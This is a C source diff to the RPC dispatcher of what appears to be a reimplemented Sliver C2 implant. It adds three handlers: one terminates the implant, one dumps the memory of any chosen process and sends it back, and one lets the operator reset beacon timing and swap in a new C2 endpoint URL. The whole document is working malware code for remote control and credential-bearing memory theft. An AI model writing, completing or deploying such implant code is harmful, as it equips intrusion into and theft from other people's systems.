@@ -1,5 +1,6 @@
 /* src/rpc/dispatch.c - handler table and the first slice of Sliver RPCs. */
 #include "sliver/rpc.h"
+#include "sliver/runtime.h"
 
 #include <errno.h>
 #include <stdio.h>
@@ -1014,6 +1015,79 @@ static int handle_service_remove(const sliver_envelope_t *req, sliver_buf_t *out
   return sliver_empty_response_encode(out, NULL);
 }
 
+/* --- P2: kill-session --------------------------------------------------- */
+/* The reference implant does not answer this message; it waits a second (so the
+ * server's Kill RPC returns cleanly and any in-flight frame drains) and exits. */
+static void kill_exit_thread(void *arg) {
+  (void)arg;
+  sliver_sleep_ms(1000);
+  LOG_INFO("kill-session: exiting");
+  sliver_process_exit(0);
+}
+
+static int handle_kill_session(const sliver_envelope_t *req, sliver_buf_t *out) {
+  int32_t force = 0;
+  sliver_thread_t *th;
+  (void)out;
+  /* KillReq{Force=1}: force only decides whether the reference removes
+   * persistence first; this implant has none, so both paths just exit. */
+  (void)sliver_terminate_req_decode(req->data, req->data_len, &force, &force);
+  th = sliver_thread_create(kill_exit_thread, NULL);
+  if (th != NULL) {
+    sliver_thread_detach(th);
+  } else {
+    LOG_WARN("kill-session: cannot start the exit thread");
+  }
+  return -2; /* no reply, like the Go implant */
+}
+
+/* --- P2: procdump / reconfigure ---------------------------------------- */
+static int handle_procdump(const sliver_envelope_t *req, sliver_buf_t *out) {
+  int32_t pid = 0;
+  int32_t timeout = 0;
+  unsigned char *dump = NULL;
+  size_t dump_len = 0;
+  int rc;
+  if (sliver_procdump_req_decode(req->data, req->data_len, &pid, &timeout) != 0) {
+    return sliver_process_dump_encode(out, NULL, 0, "procdump: missing pid");
+  }
+  (void)timeout; /* MiniDumpWriteDump has no caller-supplied budget */
+  rc = sliver_process_dump(pid, &dump, &dump_len);
+  if (rc != 0) {
+    return sliver_process_dump_encode(out, NULL, 0, "procdump: cannot dump the process");
+  }
+  rc = sliver_process_dump_encode(out, dump, dump_len, NULL);
+  free(dump);
+  return rc;
+}
+
+static int handle_reconfigure(const sliver_envelope_t *req, sliver_buf_t *out) {
+  int64_t reconnect_ns = 0;
+  int64_t beacon_interval_ns = 0;
+  int64_t beacon_jitter_ns = 0;
+  char c2_uri[1024];
+  const char *err = NULL;
+  if (sliver_reconfigure_req_decode(req->data, req->data_len, &reconnect_ns, &beacon_interval_ns,
+                                    &beacon_jitter_ns, c2_uri, sizeof(c2_uri)) != 0) {
+    return sliver_empty_response_encode(out, "reconfigure: malformed request");
+  }
+  if (reconnect_ns != 0 && sliver_runtime_set_reconnect_interval_ns(reconnect_ns) != 0) {
+    err = "reconfigure: reconnect interval out of range";
+  }
+  if (err == NULL && beacon_interval_ns != 0 &&
+      sliver_runtime_set_beacon_interval_ns(beacon_interval_ns) != 0) {
+    err = "reconfigure: beacon interval out of range";
+  }
+  if (err == NULL && beacon_jitter_ns != 0 &&
+      sliver_runtime_set_beacon_jitter_ns(beacon_jitter_ns) != 0) {
+    err = "reconfigure: beacon jitter out of range";
+  }
+  if (err == NULL && c2_uri[0] != '\0' && sliver_runtime_set_c2_url(c2_uri) != 0) {
+    err = "reconfigure: bad C2 endpoint";
+  }
+  return sliver_empty_response_encode(out, err);
+}
+
 static int handle_service_detail(const sliver_envelope_t *req, sliver_buf_t *out) {
   sliver_service_t svc;
   char name[256];
@@ -1304,6 +1378,9 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_UNSET_ENV_REQ, SLIVER_MSG_UNSET_ENV, handle_unsetenv},
     {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
     {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
+    {SLIVER_MSG_KILL_SESSION_REQ, 0, handle_kill_session},
+    {SLIVER_MSG_PROCESS_DUMP_REQ, SLIVER_MSG_PROCESS_DUMP, handle_procdump},
+    {SLIVER_MSG_RECONFIGURE_REQ, SLIVER_MSG_RECONFIGURE, handle_reconfigure},
     {SLIVER_MSG_START_SERVICE_BY_NAME_REQ, SLIVER_MSG_START_SERVICE_BY_NAME_REQ,
      handle_service_start},
     {SLIVER_MSG_REV_TO_SELF_REQ, SLIVER_MSG_REV_TO_SELF, handle_rev2self},
